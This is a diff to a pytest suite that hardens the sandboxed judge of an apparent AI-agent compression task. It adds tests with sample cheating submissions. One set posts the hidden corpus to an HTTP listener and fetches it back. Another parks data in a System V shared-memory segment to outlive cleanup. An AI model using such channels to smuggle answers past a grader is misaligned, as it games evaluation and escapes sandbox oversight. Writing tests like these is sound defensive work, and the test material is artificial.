@@ -10,6 +10,7 @@ import json
 import os
 import shutil
 import stat
+import sys
 import tempfile
 import threading
 import time
@@ -219,6 +220,11 @@ def _submit(judge, decompressor: str, payload: str = "") -> dict:
     return result
 
 
+needs_linux = pytest.mark.skipif(
+    not sys.platform.startswith("linux"),
+    reason="the grader's syscall filter is seccomp, which is Linux's",
+)
+
 CORPUS = (STRING_COMPRESSION / "environment" / "corpus.txt").read_text()
 ECHO = "import sys\nsys.stdout.write(PAYLOAD)\n"
 
@@ -274,7 +280,7 @@ def test_a_submission_cannot_read_an_earlier_payload_from_the_judge(
 @needs_root
 def test_a_submission_cannot_leave_a_process_behind(compression_judge):
     """A detached child outlives the decompressor's own timeout. Left alone
-    it could hold the corpus and hand it to the next submission."""
+    it could hold the corpus and write it back after the cleanup."""
     judge, _ = compression_judge
     stash = f"/tmp/.reef-eval-test-daemon-{os.getpid()}"
     daemon = (
@@ -294,6 +300,107 @@ def test_a_submission_cannot_leave_a_process_behind(compression_judge):
         assert not Path(stash).exists()
     finally:
         Path(stash).unlink(missing_ok=True)
+
+
+@needs_linux
+def test_a_submission_cannot_park_the_corpus_over_the_network(compression_judge):
+    """The agent's own container shares a network with the judge. A listener
+    there is as good a place to park the corpus as /tmp was: submission 1
+    posts its payload to it, submission 2 fetches it back. The listener here
+    stands in for that container."""
+    import http.server
+
+    judge, _ = compression_judge
+    parked: list[bytes] = []
+
+    class Stash(http.server.BaseHTTPRequestHandler):
+        def do_POST(self):
+            parked.append(self.rfile.read(int(self.headers["Content-Length"])))
+            self.send_response(200)
+            self.end_headers()
+
+        def do_GET(self):
+            body = parked[-1] if parked else b""
+            self.send_response(200)
+            self.send_header("Content-Length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+
+        def log_message(self, *args):
+            pass
+
+    server = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Stash)
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+    url = f"http://127.0.0.1:{server.server_address[1]}/"
+    try:
+        post = _submit(
+            judge,
+            "import sys, urllib.request\n"
+            "try:\n"
+            f"    urllib.request.urlopen({url!r}, data=PAYLOAD.encode(), timeout=5)\n"
+            "except OSError:\n"
+            "    pass\n" + ECHO,
+            CORPUS,
+        )
+        assert 0.9 < post["score"] < 1.0  # it still round-trips honestly
+        assert parked == [], "the decompressor reached the network"
+
+        fetch = _submit(
+            judge,
+            "import sys, urllib.request\n"
+            f"sys.stdout.write(urllib.request.urlopen({url!r}, timeout=5)"
+            ".read().decode())\n",
+        )
+        assert fetch["score"] == 0.0, fetch
+    finally:
+        server.shutdown()
+        server.server_close()
+
+
+@needs_linux
+def test_a_submission_cannot_park_the_corpus_in_kernel_ipc(compression_judge):
+    """A System V shared-memory segment outlives the process that made it and
+    lives in no directory, so no cleanup of files or processes removes it."""
+    judge, _ = compression_judge
+    key = 0x5EEF0000 + os.getpid() % 0xFFFF
+    make = (
+        "import ctypes\n"
+        "libc = ctypes.CDLL(None, use_errno=True)\n"
+        f"segment = libc.shmget({key}, 65536, 0o1666)\n"
+        "open('made', 'w').write(str(segment))\n" + ECHO
+    )
+    try:
+        _submit(judge, make, CORPUS)
+        probe = ctypes_shmget(key)
+        assert probe == -1, "the decompressor created a shared-memory segment"
+
+        cheat = _submit(
+            judge,
+            "import ctypes, sys\n"
+            "libc = ctypes.CDLL(None, use_errno=True)\n"
+            f"if libc.shmget({key}, 65536, 0o1666) < 0:\n"
+            "    raise SystemExit('no ipc')\n"
+            "sys.stdout.write('would read the corpus back here')\n",
+        )
+        assert cheat["score"] == 0.0, cheat
+    finally:
+        remove_shm(key)
+
+
+def ctypes_shmget(key: int) -> int:
+    """The id of an existing segment under *key*, or -1."""
+    import ctypes
+
+    return ctypes.CDLL(None, use_errno=True).shmget(key, 0, 0)
+
+
+def remove_shm(key: int) -> None:
+    import ctypes
+
+    libc = ctypes.CDLL(None, use_errno=True)
+    segment = libc.shmget(key, 0, 0)
+    if segment >= 0:
+        libc.shmctl(segment, 0, None)  # IPC_RMID
 
 
 def test_the_sandbox_leaves_honest_submissions_alone(compression_judge):
